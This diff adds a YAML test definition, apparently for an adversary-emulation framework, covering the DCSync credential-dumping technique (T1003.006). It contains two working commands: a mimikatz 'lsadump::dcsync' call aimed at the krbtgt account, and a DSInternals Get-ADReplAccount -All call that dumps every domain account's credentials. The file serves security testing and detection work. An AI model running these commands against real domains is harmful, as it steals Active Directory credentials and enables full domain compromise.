@@ -1,0 +1,45 @@
+technique_id: T1003.006
+name: 'OS Credential Dumping: DCSync'
+platform: windows
+tests:
+- name: DCSync (Active Directory)
+  description: 'Active Directory attack allowing retrieval of account information
+    without accessing memory or retrieving the NTDS database.
+
+    Works against a remote Windows Domain Controller using the replication protocol.
+
+    Privileges required: domain admin or domain controller account (by default), or
+    any other account with required rights.
+
+    [Reference](https://adsecurity.org/?p=1729)'
+  command: '#{mimikatz_path} "lsadump::dcsync /domain:#{domain} /user:#{user}@#{domain}"
+    "exit"
+
+    '
+  cleanup: ''
+  input_arguments:
+    domain:
+      description: Targeted Active Directory domain
+      type: string
+      default: '%userdnsdomain%'
+    user:
+      description: Targeted user
+      type: string
+      default: krbtgt
+    mimikatz_path:
+      description: Mimikatz windows executable
+      type: path
+      default: '%tmp%\mimikatz\x64\mimikatz.exe'
+- name: Run DSInternals Get-ADReplAccount
+  description: "The following native will run Get-ADReplAccount from DSInternals.\n\
+    Upon successful execution, domain and credentials will appear in stdout. \n[Reference](https://www.crowdstrike.com/blog/observations-from-the-stellarparticle-campaign/)\
+    \ CrowdStrike StellarParticle.\nhttps://www.dsinternals.com/en/retrieving-active-directory-passwords-remotely/"
+  command: 'Get-ADReplAccount -All -Server #{logonserver}
+
+    '
+  cleanup: ''
+  input_arguments:
+    logonserver:
+      description: ComputerName argument default %logonserver%
+      type: string
+      default: $ENV:logonserver.TrimStart("\")
